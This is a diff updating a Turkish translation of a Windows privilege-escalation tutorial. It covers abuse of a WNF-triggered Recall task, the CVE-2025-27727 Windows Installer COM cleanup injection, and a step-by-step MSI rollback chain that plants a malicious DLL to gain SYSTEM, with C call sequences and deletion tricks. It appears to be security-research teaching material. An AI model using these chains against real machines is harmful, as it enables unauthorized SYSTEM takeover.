+El ile çalıştırmayı reddeden bir zamanlanmış görev yine de ayrıcalıksız bir tetikleyici sunabilir. Ayrıcalıklı bir görevi denetlerken XML’ini dışa aktarın ve görev DACL’sinin, sorumlusunun ve eyleminin yanı sıra **tüm** tetikleyicileri inceleyin. Özellikle bir `WnfStateChangeTrigger`, Windows Bildirim Tesisi (WNF) durumunu adlandırır; bu güvenlik tanımlayıcılı durum geçerli kullanıcının bir güncelleme yayımlamasına izin veriyorsa, kullanıcı, `<AllowStartOnDemand>false</AllowStartOnDemand>`<sup>[[43]](#references)</sup>olmasına rağmen yapılandırılmış kimliği altında görevi dolaylı olarak başlatabilir.
 
-Örneğin, Recall `\Microsoft\Windows\WindowsAI\Recall\PolicyConfiguration` task'ı SYSTEM olarak çalışıyor, standart bir kullanıcının WNF state `7508BCA32C079E41` için güncelleme göndermesini kabul ediyor ve Recall devre dışı olsa bile `%LOCALAPPDATA%\CoreAIPlatform.00\UKP\{GUID}` dizinini inceliyordu.<sup>[[43]](#references)</sup>
+Örneğin, Recall `\Microsoft\Windows\WindowsAI\Recall\PolicyConfiguration` görevi SYSTEM olarak çalışıyor, standart bir kullanıcının WNF durumu `7508BCA32C079E41` için güncelleme göndermesini kabul ediyor ve Recall devre dışı olsa bile `%LOCALAPPDATA%\CoreAIPlatform.00\UKP\{GUID}` konumunu inceliyordu.<sup>[[43]](#references)</sup>
 
 ```powershell
 schtasks /query /tn "<TASK>" /xml > task.xml
 Select-String -Path .\task.xml -Pattern 'WnfStateChangeTrigger|StateName|UserId|ClassId|AllowStartOnDemand'
 ```
 
-Erişilebilirliği test etmek için `ZwUpdateWnfStateData` işlevini `ntdll.dll` içinden çözümleyin, sekiz baytlık durum adı için boş bir güncelleme gönderin ve dönüş durumunu görevin son çalıştırılma verileriyle veya Procmon etkinliğiyle ilişkilendirin. Aşağıdaki basitleştirilmiş prob, Recall görevi örneğindeki bayt dizisini kullanır; test edilen görev için dışa aktarılan baytları kullanın.<sup>[[43]](#references)</sup>
+Erişilebilirliği sınamak için `ZwUpdateWnfStateData` işlevini `ntdll.dll` içinden çözümleyin, sekiz baytlık durum adı için boş bir güncelleme gönderin ve dönüş durumunu görevin son çalıştırma verileriyle veya Procmon etkinliğiyle ilişkilendirin. Aşağıdaki basitleştirilmiş yoklama, Recall görevi örneğindeki bayt dizisini kullanır; sınadığınız görev için dışa aktarılan baytları kullanın.<sup>[[43]](#references)</sup>
 
 ```c
 #include <windows.h>
@@ -2304,33 +2305,33 @@ int main(void) {
 }
 ```
 
-### Özyinelemeli temizliği ayrıcalıklı silmeye dönüştürme
+### <span class="translation-source-anchor" id="turning-recursive-cleanup-into-privileged-deletion"></span>Özyinelemeli temizliği ayrıcalıklı silmeye dönüştürme
 
-Kullanışlı primitive yalnızca tetikleyici değil, saldırganın denetimindeki bir dizini kabul eden ayrıcalıklı bir temizleme yordamıdır. İşlemi numaralandırmadan son değişikliğe kadar izleyin: profil/oturum keşfi, joker karakterlerle seçilen alt öğeler, `SHCreateItemFromParsingName` ve `IFileOperation::DeleteItem`, daha önce denetlenmiş bir yol adının daha sonra özyinelemeli olarak izleneceğine dair güçlü göstergelerdir. Alt öğeler güvenilir dizin tanıtıcılarına göre açılıp silinmeden önce doğrulanmıyorsa, saldırgan numaralandırma ile kullanım arasındaki çözümlemeyi değiştirebilir.<sup>[[43]](#references)</sup>
+İşe yarayan temel unsur yalnızca tetikleyici değil, saldırganın denetimindeki bir dizini kabul eden ayrıcalıklı bir temizleme yordamıdır. İşlemi numaralandırmadan son değişikliğe kadar izleyin: profil/oturum keşfi, joker karakterle seçilen alt öğeler, `SHCreateItemFromParsingName` ve `IFileOperation::DeleteItem`, önceden denetlenmiş bir yol adının daha sonra özyinelemeli olarak taranacağına dair güçlü göstergelerdir. Alt öğeler güvenilir dizin tanıtıcılarına göreli olarak açılıp silinmeden önce doğrulanmıyorsa saldırgan, numaralandırma ile kullanım arasındaki yol çözümlemesini değiştirebilir.<sup>[[43]](#references)</sup>
 
-WNF tetikleyicisini aşağıda açıklanan [oplock, junction ve Object Manager symlink ikamesiyle](#from-folder-contents-delete-to-system-eop) birleştirin: oplock, temizleyici meşru alt öğeyi seçtikten sonra işlemi duraklatırken yazılabilir üst dizin değiştirilir; böylece ayrıcalıklı silme işlemi devam ettiğinde `\RPC Control` üzerinden korunan hedefe yönlendirilir. Recall zincirinde bu, belgelenmiş MSI rollback tekniği için gereken `C:\Config.Msi` dizininin SYSTEM tarafından silinmesini sağladı.<sup>[[31]](#references)[[43]](#references)</sup>
+WNF tetikleyicisini aşağıda açıklanan [oplock, junction ve Object Manager sembolik bağlantı değiştirme](#from-folder-contents-delete-to-system-eop) tekniğiyle birleştirin: oplock, temizleyiciyi meşru alt öğeyi seçtikten sonra duraklatır, ayrıcalıklı silme sürdüğünde korunan hedefe `\RPC Control` üzerinden yönelmesi için yazılabilir üst dizin değiştirilir. Recall zincirinde bu, belgelenmiş MSI geri alma tekniğinin gerektirdiği `C:\Config.Msi` konumunun SYSTEM tarafından silinmesini sağladı.<sup>[[31]](#references)[[43]](#references)</sup>
 
-### İç içe alt öğeler, yüzeysel reparse-point düzeltmelerini aşar
+### <span class="translation-source-anchor" id="nested-descendants-bypass-shallow-reparse-point-fixes"></span>İç içe alt öğeler, yüzeysel yeniden ayrıştırma noktası düzeltmelerini aşar
 
-Yalnızca saldırganın denetimindeki kökü ve doğrudan alt öğesini doğrulamak, yol adına dayalı özyinelemeli silme işlemini güvenli hâle getirmez. Bu denetlenmiş nesneleri meşru tutun ve junction/oplock ikamesini bunların altındaki başka bir alt öğeye taşıyın; `IFileOperation::DeleteItem` sonunda doğrulanmamış alt öğeye ulaşır ve onun yeni hedefini izler. CVE-2026-20941, ilk Recall yaması `UKP` ve GUID biçimli dizini doğrularken eski özyinelemeli silme işlemini koruduğu için tam olarak bu tür eksik bir düzeltmeden kaynaklandı.<sup>[[43]](#references)</sup>
+Yalnızca saldırganın denetimindeki kökü ve doğrudan alt öğesini doğrulamak, yol adına dayalı özyinelemeli silmeyi güvenli hâle getirmez. Denetlenen bu nesneleri meşru tutun ve junction/oplock değiştirme işlemini bunların altındaki ek bir alt öğeye taşıyın; `IFileOperation::DeleteItem` sonunda doğrulanmamış alt öğeye ulaşır ve onun yeni hedefini izler. CVE-2026-20941, ilk Recall yaması `UKP` konumunu ve GUID biçimli dizini doğruladıktan sonra eski özyinelemeli silme işlemini koruduğu için, tam olarak bu tür eksik bir düzeltmeden kaynaklandı.<sup>[[43]](#references)</sup>
 
-Güvenli yöntem, **her alt öğeyi** önceden güvenilen bir dizin tanıtıcısına göre açmak, çözümlenen son yolu/nesneyi alıp doğrulamak ve silme disposition'ını bu doğrulanmış tanıtıcıya uygulamaktır. Bir öneki doğrulayıp ardından yeniden yol adına dayalı özyinelemeli silme işlemine dönmeyin. Yama incelemesi sırasında gerçek çağrı noktasındaki yapıları da inceleyin: bu durumda `NtCreateFile` içindeki `OBJECT_ATTRIBUTES` yapısının çalışma zamanında incelenmesi, `RootDirectory` alanının null olmadığını ve `{GUID}\\secure_file.lock` adının göreli olduğunu göstererek, ikinci bir `FILE_DELETE_ON_CLOSE` primitive'i olduğunu öne süren yanıltıcı decompiler çıktısını çürüttü.<sup>[[43]](#references)</sup>
+Güvenli yöntem, **her alt öğeyi** önceden güvenilen bir dizin tanıtıcısına göreli olarak açmak, çözümlenmiş son yolu/nesneyi alıp doğrulamak ve silme durumunu bu doğrulanmış tanıtıcıya uygulamaktır. Bir öneki doğrulayıp ardından yeniden özyinelemeli, yol adına dayalı silmeye dönmeyin. Yama incelemesi sırasında gerçek çağrı noktasındaki yapıları da inceleyin: bu örnekte `OBJECT_ATTRIBUTES` yapısının `NtCreateFile` çağrısındaki çalışma zamanı incelemesi, null olmayan bir `RootDirectory` ve göreli bir `{GUID}\\secure_file.lock` adı olduğunu gösterdi; bu da ikinci bir `FILE_DELETE_ON_CLOSE` temel öğesi bulunduğunu öne süren yanıltıcı derleyici çözümleme çıktısını çürüttü.<sup>[[43]](#references)</sup>
 
-## İstediğiniz Klasörü Silme/Taşıma/Yeniden Adlandırmadan SYSTEM EoP'ye
+## <span class="translation-source-anchor" id="from-arbitrary-folder-deletemoverename-to-system-eop"></span>Keyfi Klasör Silme/Taşıma/Yeniden Adlandırmadan SYSTEM Yetki Yükseltmesine
 
-[**Bu blog gönderisinde**](https://www.zerodayinitiative.com/blog/2022/3/16/abusing-arbitrary-file-deletes-to-escalate-privilege-and-other-great-tricks) açıklanan, exploit kodu [**burada mevcut**](https://github.com/thezdi/PoC/tree/main/FilesystemEoPs) olan teknik.<sup>[[31]](#references)[[32]](#references)</sup>
+[**Bu blog gönderisinde**](https://www.zerodayinitiative.com/blog/2022/3/16/abusing-arbitrary-file-deletes-to-escalate-privilege-and-other-great-tricks) açıklanan teknik ve istismar kodu [**burada**](https://github.com/thezdi/PoC/tree/main/FilesystemEoPs) bulunabilir.<sup>[[31]](#references)[[32]](#references)</sup>
 
-Saldırı, kaldırma işlemi sırasında meşru dosyaları zararlı dosyalarla değiştirmek için Windows Installer'ın rollback özelliğini kötüye kullanır. Bunun için saldırganın, `C:\Config.Msi` klasörünü ele geçirmek amacıyla kullanılacak bir **zararlı MSI installer** oluşturması gerekir. Windows Installer daha sonra bu klasörü diğer MSI paketlerini kaldırırken rollback dosyalarını saklamak için kullanır; bu dosyalar, zararlı payload'ı içerecek şekilde değiştirilmiş olur.
+Saldırı, temel olarak Windows Installer’ın geri alma özelliğini kötüye kullanarak kaldırma işlemi sırasında meşru dosyaları kötü amaçlı dosyalarla değiştirmekten ibarettir. Bunun için saldırganın, `C:\Config.Msi` klasörünü ele geçirmek üzere kullanılacak **kötü amaçlı bir MSI yükleyicisi** oluşturması gerekir; bu klasör daha sonra Windows Installer tarafından, diğer MSI paketleri kaldırılırken geri alma dosyalarını depolamak için kullanılacaktır; söz konusu geri alma dosyaları, kötü amaçlı yükü içerecek şekilde değiştirilmiş olacaktır.
 
-### Windows Installer COM cleanup-path injection (CVE-2025-27727)
+### <span class="translation-source-anchor" id="windows-installer-com-cleanup-path-injection-cve-2025-27727"></span>Windows Installer COM temizleme yolu enjeksiyonu (CVE-2025-27727)
 
-Düşük ayrıcalıklı bir istemci, `CMsiConfigurationManager` COM nesnesi (CLSID/IID `{000C101C-0000-0000-C000-000000000046}`) üzerinden SYSTEM olarak çalışan `msiexec.exe` servisine erişebilir. Tersine mühendislik, ilgili `IMsiServer` çağrılarının vtable'daki `0xA0` ofsetinde `MsiBeginTransactionW`, `0xC8` ofsetinde `SetEEUIDirectoryAndFilter` ve `0x50` ofsetinde `CleanupTempPackages` olduğunu ortaya çıkardı. Bu adlar ve ofsetler tersine mühendislikle belirlenmiştir ve farklı build'lerde değişiklik gösterebilir.<sup>[[41]](#references)</sup>
+Düşük ayrıcalıklı bir istemci, `CMsiConfigurationManager` COM nesnesi (CLSID/IID `{000C101C-0000-0000-C000-000000000046}`) üzerinden SYSTEM olarak çalışan `msiexec.exe` hizmetine erişebilir. Tersine mühendislik sonucunda, ilgili `IMsiServer` çağrılarının vtable `0xA0` ofsetindeki `MsiBeginTransactionW`, `0xC8` ofsetindeki `SetEEUIDirectoryAndFilter` ve `0x50` ofsetindeki `CleanupTempPackages` olduğu belirlendi. Bu adlar ve ofsetler tersine mühendislikle belirlenmiştir ve derlemeler arasında değişiklik gösterebilir.<sup>[[41]](#references)</sup>
 
-Yönetici olmayan bir kullanıcı için `SetEEUIDirectoryAndFilter`, yalnızca sağlanan yolu `DELETE`, `FILE_FLAG_BACKUP_SEMANTICS` ve `FILE_FLAG_OPEN_REPARSE_POINT` ile açarken çağıranı impersonate eder. Bu, çağıranın dizini silebildiğini kanıtlar ve bir reparse point'in izlenmesini önler; ancak denetlenen file object'i sonraki temizleme işlemine bağlamaz veya bu nesnenin Windows Installer tarafından oluşturulduğunu kanıtlamaz.<sup>[[41]](#references)</sup>
+Yönetici olmayan bir kullanıcı için `SetEEUIDirectoryAndFilter`, yalnızca sağlanan yolu `DELETE`, `FILE_FLAG_BACKUP_SEMANTICS` ve `FILE_FLAG_OPEN_REPARSE_POINT` ile açarken çağıran kullanıcının kimliğine bürünür. Bu, çağıranın dizini silebildiğini kanıtlar ve bir yeniden ayrıştırma noktasının izlenmesini önler; ancak sonraki temizleme işlemini denetlenen dosya nesnesine bağlamaz ve dosyanın Windows Installer tarafından oluşturulduğunu kanıtlamaz.**değil** <sup>[[41]](#references)</sup>
 
-`MsiBeginTransactionW` çağrısından sonra `SetEEUIDirectoryAndFilter`, çağıranın filter argümanından bağımsız olarak yolu klasör olarak zamanlar. Servis, `HKLM\Software\Microsoft\Windows\CurrentVersion\Installer\TempPackages` altında adlandırılmış bir `REG_DWORD` değeri yazar: değer adı çağıranın denetimindeki yoldur ve `0x00000002` verisi klasör bayrağıdır. Ardından `CleanupTempPackages(NULL, FALSE)` doğrudan temizleme işlemine girer. Yükseltilmiş yetkilerle çalışan işçi, kayıt defteri değerlerini numaralandırır ve klasör girdilerini yolun kaynağını denetlemeden özyinelemeli `FDeleteFolder` yordamına iletir. Normal kaldırma başarısız olursa kod ayrıca `LockdownPath` çağırır, dosya özniteliklerini temizler ve yeniden dener.<sup>[[41]](#references)</sup>
+`MsiBeginTransactionW` çağrısından sonra `SetEEUIDirectoryAndFilter`, çağıranın filtre bağımsız değişkeninden bağımsız olarak yolu klasör olarak zamanlar. Hizmet, `HKLM\Software\Microsoft\Windows\CurrentVersion\Installer\TempPackages` altında adlandırılmış bir `REG_DWORD` değeri yazar: değer adı, çağıranın denetimindeki yoldur; `0x00000002` verisi ise klasör bayrağıdır. Ardından `CleanupTempPackages(NULL, FALSE)` doğrudan temizleme işlemine geçer. Yükseltilmiş ayrıcalıklarla çalışan işçi süreç, kayıt defteri değerlerini numaralandırır ve klasör girdilerini, yolun kaynağını doğrulamadan özyinelemeli `FDeleteFolder` işlevine iletir. Normal kaldırma başarısız olursa kod ayrıca `LockdownPath` işlevini çağırır, dosya özniteliklerini temizler ve yeniden dener.<sup>[[41]](#references)</sup>
 
-`msi.dll` dosyasından çıkarılan asgari çağrı dizisi şöyledir:<sup>[[41]](#references)</sup>
+`msi.dll` dosyasından elde edilen asgari çağrı sırası şöyledir:<sup>[[41]](#references)</sup>
 
 ```c
 CreateDirectoryW(L"C:\\Config.Msi", NULL);
@@ -2344,96 +2345,96 @@ server->SetEEUIDirectoryAndFilter(L"C:\\Config.Msi", 0);
 server->CleanupTempPackages(NULL, FALSE);
 ```
 
-Kullanışlı primitive, junction yönlendirmesi yerine path reuse kullanmaktır. Saldırganın oluşturduğu `C:\Config.Msi` dizinini kaydedin, silin ve Windows Installer’ın daha sonra korumalı rollback verileriyle aynı path’i yeniden oluşturmasını sağlayın. Temizleme işlemi, eski `TempPackages` adına güvenerek yeni dizini SYSTEM olarak siler. Reparse point gerekmediğinden bu yöntem, `FILE_FLAG_OPEN_REPARSE_POINT` ve yönlendirme güveni azaltımının amaçlanan sınırını aşar.<sup>[[41]](#references)</sup>
+İşe yarayan ilkel, bir junction yönlendirmesi değil, yolun yeniden kullanılmasıdır. Saldırganın oluşturduğu bir `C:\Config.Msi` kaydettirin, bunu kaldırın ve Windows Installer'ın daha sonra korumalı geri alma verileriyle aynı yol adını yeniden oluşturmasını sağlayın. Temizleme işlemi, güncelliğini yitirmiş `TempPackages` adına güvenir ve yeni dizini SYSTEM olarak siler. Herhangi bir yeniden ayrıştırma noktası gerekmediğinden bu yöntem, `FILE_FLAG_OPEN_REPARSE_POINT` tarafından amaçlanan sınırı ve yönlendirme güveni azaltımını aşar.<sup>[[41]](#references)</sup>
 
-Bu silme primitive’i aşağıdaki rollback zincirine uyar: ayrı `Installer\Folders` kaydını koruyun, korumalı `C:\Config.Msi` dizinini silin, NULL DACL ile yeniden oluşturun ve installer DACL’yi sıkılaştırmadan önce `WRITE_DAC` izni verilmiş bir handle’ı açık tutun. Önceden açılmış handle, `NtSetSecurityObject` ile izin verici bir DACL’yi geri yükleyebilir; ardından rollback devam etmeden önce oluşturulan `.rbs` değiştirilebilir.<sup>[[41]](#references)</sup>
+Bu silme ilkeli aşağıdaki geri alma zincirine uyar: ayrı `Installer\Folders` kaydını koruyun, korumalı `C:\Config.Msi` dizinini silin, bunu NULL DACL ile yeniden oluşturun ve yükleyici DACL'yi sıkılaştırmadan önce `WRITE_DAC` izni verilmiş bir tanıtıcıyı açık tutun. Önceden açılmış tanıtıcı, `NtSetSecurityObject` ile izin veren bir DACL'yi geri yükleyebilir; ardından geri alma sürdürülmeden önce oluşturulan `.rbs` değiştirilebilir.<sup>[[41]](#references)</sup>
 
-Microsoft, yeni feature gate etkin olduğunda `CMsiTransaction::SetEEUIDirectoryAndFilter` metodunun `ScheduleFileOrFolderDelete` çağırmasını engelleyerek bu yolu düzeltti. COM çağrısı yine de başarı döndürebilir, ancak saldırganın denetimindeki path’i artık `TempPackages` içine eklemez. Yama testi olarak metodun başarılı dönüşünü kullanmak yerine Nisan 2025 Windows güvenlik güncellemelerini yükleyin.<sup>[[41]](#references)[[42]](#references)</sup>
+Microsoft, yeni özellik geçidi etkin olduğunda `CMsiTransaction::SetEEUIDirectoryAndFilter` işlevinin `ScheduleFileOrFolderDelete` çağırmasını engelleyerek bu yolu düzeltti. COM çağrısı yine de başarı döndürebilir, ancak artık saldırganın denetimindeki yolu `TempPackages` içine yerleştirmez. Yöntemin başarıyla dönmesini yama testi olarak kullanmak yerine Nisan 2025 Windows güvenlik güncelleştirmelerini uygulayın.<sup>[[41]](#references)[[42]](#references)</sup>
 
 Özetlenen teknik şöyledir:
 
-1. **Aşama 1 – Hijack için hazırlık (`C:\Config.Msi` dizinini boş bırakın)**
+1. **Aşama 1 – Ele geçirme için hazırlık (`C:\Config.Msi` klasörünü boş bırakın)**
 
-- Adım 1: MSI’ı yükleyin
+- 1\. Adım: MSI’ı yükleyin
     - Yazılabilir bir klasöre (`TARGETDIR`) zararsız bir dosya (ör. `dummy.txt`) yükleyen bir `.msi` oluşturun.
-    - **Yönetici olmayan bir kullanıcının** çalıştırabilmesi için installer’ı **"UAC Compliant"** olarak işaretleyin.
-    - Yükleme sonrasında dosyanın **handle**’ını açık tutun.
+    - Yükleyiciyi **"UAC uyumlu"** olarak işaretleyin; böylece **yönetici olmayan bir kullanıcı** da çalıştırabilir.
+    - Yükleme sonrasında dosyanın **tanıtıcısını** açık tutun.
 
-- Adım 2: Uninstall işlemini başlatın
-    - Aynı `.msi`’ı uninstall edin.
-    - Uninstall işlemi dosyaları `C:\Config.Msi` dizinine taşımaya ve `.rbf` dosyalarına (rollback yedekleri) yeniden adlandırmaya başlar.
-    - Dosya `C:\Config.Msi\<random>.rbf` olduğunda tespit etmek için açık dosya handle’ını **`GetFinalPathNameByHandle` kullanarak yoklayın**.
+- 2\. Adım: Kaldırma işlemini başlatın
+    - Aynı `.msi` dosyasını kaldırın.
+    - Kaldırma işlemi dosyaları `C:\Config.Msi` klasörüne taşımaya ve adlarını `.rbf` dosyaları (geri alma yedekleri) olarak değiştirmeye başlar.
+    - Dosya `C:\Config.Msi\<random>.rbf` durumuna geçtiğinde algılamak için **açık dosya tanıtıcısını** `GetFinalPathNameByHandle` kullanarak yoklayın.
 
-- Adım 3: Özel senkronizasyon
-    - `.msi`, şu işlemleri yapan bir **özel uninstall action (`SyncOnRbfWritten`)** içerir:
-        - `.rbf` yazıldığında sinyal verir.
-        - Ardından uninstall işlemine devam etmeden önce başka bir event’i **bekler**.
+- 3\. Adım: Özel eşitleme
+    - `.msi`, şu işlemi gerçekleştiren bir **özel kaldırma eylemi (`SyncOnRbfWritten`)** içerir:
+        - `.rbf` dosyasının yazıldığını bildirir.
+        - Ardından kaldırma işlemine devam etmeden önce başka bir olayda **bekler** .
 
-- Adım 4: `.rbf` dosyasının silinmesini engelleyin
-    - Sinyal geldiğinde, `.rbf` dosyasını `FILE_SHARE_DELETE` olmadan **açın** — bu, dosyanın **silinmesini engeller**.
-    - Ardından uninstall işleminin tamamlanabilmesi için karşı tarafa **sinyal gönderin**.
-    - Windows Installer `.rbf` dosyasını silemez; tüm içerikleri silemediği için **`C:\Config.Msi` kaldırılmaz**.
+- 4\. Adım: `.rbf` dosyasının silinmesini engelleyin
+    - Sinyal geldiğinde `.rbf` dosyasını `FILE_SHARE_DELETE` olmadan **açın** — bu, dosyanın **silinmesini önler**.
+    - Ardından kaldırma işleminin tamamlanabilmesi için **geri sinyal gönderin** .
+    - Windows Installer `.rbf` dosyasını silemez ve tüm içeriği silemediği için **`C:\Config.Msi` kaldırılmaz**.
 
-- Adım 5: `.rbf` dosyasını elle silin
-    - Siz (saldırgan) `.rbf` dosyasını elle silin.
-    - Artık **`C:\Config.Msi` boştur** ve hijack edilmeye hazırdır.
+- 5\. Adım: `.rbf` dosyasını elle silin
+    - Siz (saldırgan), `.rbf` dosyasını elle silin.
+    - Artık **`C:\Config.Msi` boştur** ve ele geçirilmek için hazırdır.
 
-> Bu noktada, `C:\Config.Msi` dizinini silmek için **SYSTEM düzeyindeki rastgele klasör silme açığını tetikleyin**.
+> Bu noktada, **`C:\Config.Msi` klasörünü silmek için SYSTEM düzeyindeki rastgele klasör silme güvenlik açığını tetikleyin** .
 
-2. **Aşama 2 – Rollback script’lerini kötü amaçlı olanlarla değiştirme**
+2. **Aşama 2 – Geri alma betiklerini kötü amaçlı betiklerle değiştirme**
 
-- Adım 6: `C:\Config.Msi` dizinini zayıf ACL’lerle yeniden oluşturun
+- 6\. Adım: `C:\Config.Msi` klasörünü zayıf ACL’lerle yeniden oluşturun
     - `C:\Config.Msi` klasörünü kendiniz yeniden oluşturun.
-    - **Zayıf DACL’ler** (ör. Everyone:F) ayarlayın ve `WRITE_DAC` iznine sahip bir handle’ı **açık tutun**.
+    - **Zayıf DACL'ler** (ör. Everyone:F) ayarlayın ve `WRITE_DAC` ile bir tanıtıcıyı **açık tutun** .
 
-- Adım 7: Başka bir yükleme çalıştırın
-    - `.msi`’ı şu ayarlarla tekrar yükleyin:
+- Adım 7: Başka Bir Kurulum Çalıştırın
+    - `.msi` dosyasını şu değerlerle yeniden yükleyin:
         - `TARGETDIR`: Yazılabilir konum.
         - `ERROROUT`: Zorunlu bir hatayı tetikleyen değişken.
-    - Bu yükleme, `.rbs` ve `.rbf` dosyalarını okuyan **rollback’i** yeniden tetiklemek için kullanılacaktır.
+    - Bu kurulum, `.rbs` ve `.rbf` dosyalarını okuyan **geri alma** işlemini yeniden tetiklemek için kullanılacaktır.
 
-- Adım 8: `.rbs` dosyasını izleyin
-    - Yeni bir `.rbs` dosyası görünene kadar `C:\Config.Msi` dizinini izlemek için `ReadDirectoryChangesW` kullanın.
-    - Dosya adını kaydedin.
+- Adım 8: `.rbs` Dosyasını İzleyin
+    - Yeni bir `.rbs` dosyası görünene kadar `ReadDirectoryChangesW` kullanarak `C:\Config.Msi` konumunu izleyin.
+    - Dosya adını yakalayın.
 
-- Adım 9: Rollback öncesinde senkronize edin
-    - `.msi`, şu işlemleri yapan bir **özel install action (`SyncBeforeRollback`)** içerir:
-        - `.rbs` oluşturulduğunda bir event’e sinyal gönderir.
-        - Ardından devam etmeden önce **bekler**.
+- Adım 9: Geri Almadan Önce Eşitleyin
+    - `.msi` dosyası şu işlemi yapan bir **özel yükleme eylemi (`SyncBeforeRollback`)** içerir:
+        - `.rbs` oluşturulduğunda bir olay sinyali gönderir.
+        - Ardından devam etmeden önce **bekler** .
 
-- Adım 10: Zayıf ACL’leri yeniden uygulayın
-    - `.rbs created` event’ini aldıktan sonra:
-        - Windows Installer, `C:\Config.Msi` dizinine **güçlü ACL’leri yeniden uygular**.
-        - Ancak hâlâ `WRITE_DAC` iznine sahip bir handle’ınız olduğundan, **zayıf ACL’leri yeniden uygulayabilirsiniz**.
+- Adım 10: Zayıf ACL'yi Yeniden Uygulayın
+    - `.rbs created` olayını aldıktan sonra:
+        - Windows Installer, `C:\Config.Msi` konumuna **güçlü ACL'leri yeniden uygular** .
+        - Ancak hâlâ `WRITE_DAC` yetkisine sahip bir tanıtıcınız olduğundan, **zayıf ACL'leri** yeniden uygulayabilirsiniz.
 
-> ACL’ler **yalnızca handle açılırken denetlenir**; bu nedenle klasöre yazmaya devam edebilirsiniz.
+> ACL'ler **yalnızca tanıtıcı açılırken uygulanır**; bu nedenle klasöre yazmaya devam edebilirsiniz.
 
-- Adım 11: Sahte `.rbs` ve `.rbf` dosyalarını yerleştirin
-    - `.rbs` dosyasının üzerine, Windows’a şunu yaptıran **sahte bir rollback script’i** yazın:
-        - `.rbf` dosyanızı (kötü amaçlı DLL) **ayrıcalıklı bir konuma** (ör. `C:\Program Files\Common Files\microsoft shared\ink\HID.DLL`) geri yüklemesini.
-    - **SYSTEM düzeyinde kötü amaçlı payload DLL** içeren sahte `.rbf` dosyanızı yerleştirin.
+- Adım 11: Sahte `.rbs` ve `.rbf` Dosyalarını Bırakın
+    - `.rbs` dosyasının üzerine, Windows'a şunları yapmasını söyleyen **sahte bir geri alma betiği** yazın:
+        - `.rbf` dosyanızı (kötü amaçlı DLL), **ayrıcalıklı bir konuma** (ör. `C:\Program Files\Common Files\microsoft shared\ink\HID.DLL`) geri yükleyin.
+    - **SYSTEM düzeyinde kötü amaçlı bir yük DLL'si** içeren sahte `.rbf` dosyanızı bırakın.
 
-- Adım 12: Rollback’i tetikleyin
-    - Installer’ın devam etmesi için senkronizasyon event’ine sinyal gönderin.
-    - Yüklemeyi bilinen bir noktada **kasten başarısız kılmak** üzere bir **type 19 custom action (`ErrorOut`)** yapılandırılmıştır.
-    - Bu, **rollback’in başlamasına** neden olur.
+- Adım 12: Geri Almayı Tetikleyin
+    - Yükleyicinin devam etmesi için eşitleme olayını sinyalle tetikleyin.
+    - Bir **19 türü özel eylem (`ErrorOut`)** , bilinen bir noktada **yüklemenin kasıtlı olarak başarısız olmasını** sağlayacak şekilde yapılandırılır.
+    - Bu, **geri almanın başlamasına** neden olur.
 
-- Adım 13: SYSTEM DLL’inizi yükler
+- 13\. adım: SYSTEM DLL'inizi yükler
     - Windows Installer:
         - Kötü amaçlı `.rbs` dosyanızı okur.
-        - `.rbf` DLL’inizi hedef konuma kopyalar.
-    - Artık **SYSTEM tarafından yüklenen bir path’te** kötü amaçlı DLL’iniz vardır.
+        - `.rbf` DLL'inizi hedef konuma kopyalar.
+    - Artık **SYSTEM tarafından yüklenen bir yoldaki kötü amaçlı DLL'iniz** var.
 
-- Son adım: SYSTEM kodunu çalıştırın
-    - Hijack ettiğiniz DLL’i yükleyen, güvenilir ve **auto-elevated** bir binary’yi (ör. `osk.exe`) çalıştırın.
-    - **Bitti**: Kodunuz **SYSTEM olarak** çalıştırılır.
+- Son adım: SYSTEM kodunu çalıştırma
+    - Ele geçirdiğiniz DLL'i yükleyen güvenilir bir **otomatik yükseltilen ikili dosyayı** (ör. `osk.exe`) çalıştırın.
+    - **İşte oldu**: Kodunuz **SYSTEM olarak** çalıştırılır.
 
 
-### Rastgele Dosya Silme/Taşıma/Yeniden Adlandırma Açığından SYSTEM EoP’ye
+### <span class="translation-source-anchor" id="from-arbitrary-file-deletemoverename-to-system-eop"></span>Rastgele Dosya Silme/Taşıma/Yeniden Adlandırmadan SYSTEM EoP'ye
 
-Ana MSI rollback tekniği (bir önceki teknik), **tüm bir klasörü** (ör. `C:\Config.Msi`) silebildiğinizi varsayar. Peki açığınız yalnızca **rastgele dosya silmeye** izin veriyorsa?
+Ana MSI geri alma tekniği (bir önceki), **bir klasörün tamamını** (ör. `C:\Config.Msi`) silebildiğinizi varsayar. Peki ya güvenlik açığınız yalnızca **rastgele dosyaları silmeye** izin veriyorsa?
 
-**NTFS dahili yapısından** yararlanabilirsiniz: her klasörün şu adlı gizli bir alternate data stream’i vardır:
+**NTFS iç işleyişinden** yararlanabilirsiniz: her klasörün şu adlı gizli bir alternatif veri akışı vardır:
 
 ```
 C:\SomeFolder::$INDEX_ALLOCATION
@@ -2441,24 +2442,24 @@ C:\SomeFolder::$INDEX_ALLOCATION
 
 Bu akış, klasörün **dizin meta verilerini** depolar.
 
-Dolayısıyla, bir klasörün **`::$INDEX_ALLOCATION` akışını silerseniz**, NTFS klasörün tamamını dosya sisteminden **kaldırır**.
+Dolayısıyla, bir klasörün **`::$INDEX_ALLOCATION` akışını silerseniz** , NTFS klasörün tamamını dosya sisteminden **kaldırır** .
 
-Bunu şu gibi standart dosya silme API'lerini kullanarak yapabilirsiniz:
+Bunu şu standart dosya silme API'lerini kullanarak yapabilirsiniz:
 ```c
 DeleteFileW(L"C:\\Config.Msi::$INDEX_ALLOCATION");
 ```
 
-> Bir *file* delete API çağırıyor olsanız bile, **klasörün kendisini siler**.
+> Bir *dosya* silme API'sini çağırıyor olsanız da **klasörün kendisini siler**.
 
-### Klasör İçeriğini Silmeden SYSTEM EoP'ye
-Primitive'iniz rastgele dosyaları/klasörleri silmenize izin vermiyor, ancak saldırganın kontrolündeki bir klasörün *içeriğini* silmenize **izin veriyorsa** ne olur?
+### <span class="translation-source-anchor" id="from-folder-contents-delete-to-system-eop"></span>Klasör İçeriğini Silmeden SYSTEM EoP'ye
+İlkel işleminiz rastgele dosya/klasörleri silmenize izin vermiyor, ancak saldırganın denetimindeki bir klasörün ***içeriğini* silmenize izin veriyorsa** ne olur?
 
-1. Step 1: Bir yem klasörü ve dosyası oluşturun
+1. 1\. adım: Yem klasörünü ve dosyasını ayarlama
 - Oluşturun: `C:\temp\folder1`
-- İçine şunu ekleyin: `C:\temp\folder1\file1.txt`
+- İçine: `C:\temp\folder1\file1.txt`
 
-2. Step 2: `file1.txt` üzerinde bir **oplock** ayarlayın
